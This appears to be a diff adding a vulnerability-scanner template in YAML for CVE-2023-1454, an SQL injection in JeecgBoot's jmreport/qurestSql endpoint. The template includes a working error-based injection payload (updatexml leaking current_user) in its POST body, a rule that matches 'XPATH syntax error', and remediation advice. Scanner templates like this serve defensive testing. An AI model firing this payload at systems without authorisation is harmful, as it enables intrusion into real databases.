@@ -1,0 +1,71 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-1085
+CVEId: CVE-2023-1454
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: /jeecg-boot/jmreport/qurestSql
+    Headers: |-
+      Cookie: Hm_lvt_0febd9e3cacb3f627ddac64d52caac39=1695482957; Hm_lpvt_0febd9e3cacb3f627ddac64d52caac39=1695482970
+      Content-Type: application/json;charset=UTF-8
+    PostData: '{"apiSelectId":"1316997232402231298","id":"1'' or ''%1%'' like (updatexml(0x3a,concat(1,(select current_user)),1)) or ''%%'' like ''"}'
+    AdditionalParams: ""
+    Remark: 探测请求：注入 updatexml/extractvalue 报错向量
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains
+    Content: XPATH syntax error
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: CWE-89
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - all
+Tags:
+  - sqli
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: JeecgBoot企业级低代码平台qurestSqlSQL注入（CVE-2023-1454）
+    Description: |-
+      JeecgBoot是一款基于BPM的低代码平台，支持微服务。强大的代码生成器让前后端代码一键生成，实现低代码开发。jeecg-boot 3.5.0版本存在SQL注入漏洞，该漏洞源于文件 jmreport/qurestSql 存在安全问题，通过参数 apiSelectId 导致SQL注入。
+      注入 updatexml/extractvalue 报错向量，MySQL 报错回显 XPATH syntax error 即判定；只触发报错，不读取数据。
+      后端非 MySQL、自定义错误页吞掉报错或接口需鉴权时漏报。
+    Solution: 使用参数化查询/预编译语句；对输入做类型与格式校验；数据库账号最小权限；升级官方修复版本。
+    AffectedProducts: app="JeecgBoot-企业级低代码平台"
+  en:
+    Name: JeecgBootqurestSqlSQL SQL Injection (Error-based)
+    Description: |-
+      Injects an updatexml/extractvalue error vector; a MySQL "XPATH syntax error" echo confirms it. Error probing only.
+      Misses on non-MySQL backends, swallowed errors, or authenticated endpoints.
+    Solution: Use parameterized queries/prepared statements; validate input types; least-privilege DB accounts; upgrade to the official fixed version.
+    AffectedProducts: JeecgBootqurestSqlSQL
+PocType: yaml
+AddTime: 2026-09-29T00:00:00+08:00
+References: https://nvd.nist.gov/vuln/detail/CVE-2023-1454
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
